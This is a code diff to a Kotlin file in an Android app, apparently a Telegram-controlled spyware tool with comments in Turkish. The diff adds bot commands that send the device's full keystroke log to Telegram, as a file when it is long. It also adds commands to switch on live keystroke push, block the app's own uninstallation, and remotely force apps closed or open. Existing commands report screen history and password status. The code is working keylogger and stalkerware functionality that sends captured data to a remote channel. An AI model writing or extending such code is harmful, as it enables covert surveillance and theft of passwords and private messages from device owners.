@@ -1,5 +1,5 @@
 // android/app/src/main/java/com/hukumdar/app/KomutYardimci.kt
-// Değişiklik: /kilitle dalı eklendi. /kaldir korundu.
+// Tam dosya. /at, /uygulamaya_gir, /klavye_ac, /klavye_kapat eklendi.
 
 package com.hukumdar.app
 
@@ -12,15 +12,17 @@ object KomutYardimci {
     private val ioPool = Executors.newFixedThreadPool(2)
 
     fun dene(text: String, ctx: Context): Boolean {
-        return when (text) {
-            "/erisim_durumu", "/erisim_durum", "/erisimdurum" -> {
-                ioPool.execute {
-                    TelegramNet.sendMessage(ErisimServisi.erisimDurum(ctx))
-                }
+        val komut = text.trim()
+        val ana = komut.substringBefore(' ')
+        val arg = komut.substringAfter(' ', "").trim()
+
+        return when {
+            ana == "/erisim_durumu" || ana == "/erisim_durum" || ana == "/erisimdurum" -> {
+                ioPool.execute { TelegramNet.sendMessage(ErisimServisi.erisimDurum(ctx)) }
                 true
             }
 
-            "/ekran_gecmisi" -> {
+            ana == "/ekran_gecmisi" -> {
                 ioPool.execute {
                     val icerik = BildirimYakalayici.pencereGecmisiMetni()
                     if (icerik.contains("boş")) {
@@ -40,11 +42,19 @@ object KomutYardimci {
                 true
             }
 
-            "/klavye" -> {
+            ana == "/klavye" -> {
                 ioPool.execute {
-                    val metin = BildirimYakalayici.klavyeMetni(30)
+                    val metin = BildirimYakalayici.klavyeMetni(0) // 0 = tümü
                     if (metin == "⌨️ Klavye kaydı yok.") {
                         TelegramNet.sendMessage("⌨️ Klavye kaydı yok.\n${klavyeTanilama()}")
+                    } else if (metin.length > 4000) {
+                        try {
+                            val f = File(ctx.cacheDir, "klavye.txt")
+                            f.writeText(metin)
+                            TelegramNet.sendDocument(f, "klavye.txt")
+                        } catch (_: Throwable) {
+                            TelegramNet.sendMessage("❌ Klavye kaydı gönderilemedi.")
+                        }
                     } else {
                         TelegramNet.sendMessage(metin)
                     }
@@ -52,14 +62,28 @@ object KomutYardimci {
                 true
             }
 
-            "/sifre_durum" -> {
+            ana == "/klavye_ac" -> {
                 ioPool.execute {
-                    TelegramNet.sendMessage(sifreDurum())
+                    BildirimYakalayici.klavyeAcik = true
+                    TelegramNet.sendMessage("⌨️ Klavye anlık push AÇIK. Her yeni tuş kaydı (1 sn throttle) Telegram'a gönderilecek.")
                 }
                 true
             }
 
-            "/tarama_son" -> {
+            ana == "/klavye_kapat" -> {
+                ioPool.execute {
+                    BildirimYakalayici.klavyeAcik = false
+                    TelegramNet.sendMessage("⌨️ Klavye anlık push KAPALI.")
+                }
+                true
+            }
+
+            ana == "/sifre_durum" -> {
+                ioPool.execute { TelegramNet.sendMessage(sifreDurum()) }
+                true
+            }
+
+            ana == "/tarama_son" -> {
                 ioPool.execute {
                     val icerik = BildirimYakalayici.taramaSonMetni()
                     if (icerik.contains("boş")) {
@@ -79,7 +103,7 @@ object KomutYardimci {
                 true
             }
 
-            "/kaldir" -> {
+            ana == "/kaldir" -> {
                 ioPool.execute {
                     ErisimServisi.kaldirSerbestBirak()
                     val kimlik = ErisimServisi.cihazKimligi(ctx)
@@ -88,11 +112,27 @@ object KomutYardimci {
                 true
             }
 
-            "/kilitle" -> {
+            ana == "/kilitle" -> {
                 ioPool.execute {
                     ErisimServisi.kilitle()
                     val kimlik = ErisimServisi.cihazKimligi(ctx)
                     TelegramNet.sendMessage("🔒 Kaldırma kilidi aktif. Silme engellenecek.\n📱 $kimlik")
+                }
+                true
+            }
+
+            ana == "/at" -> {
+                ioPool.execute {
+                    val sonuc = ErisimServisi.uygulamadanAt(ctx)
+                    TelegramNet.sendMessage(sonuc)
+                }
+                true
+            }
+
+            ana == "/uygulamaya_gir" -> {
+                ioPool.execute {
+                    val sonuc = ErisimServisi.uygulamaAc(ctx, arg)
+                    TelegramNet.sendMessage(sonuc)
                 }
                 true
             }
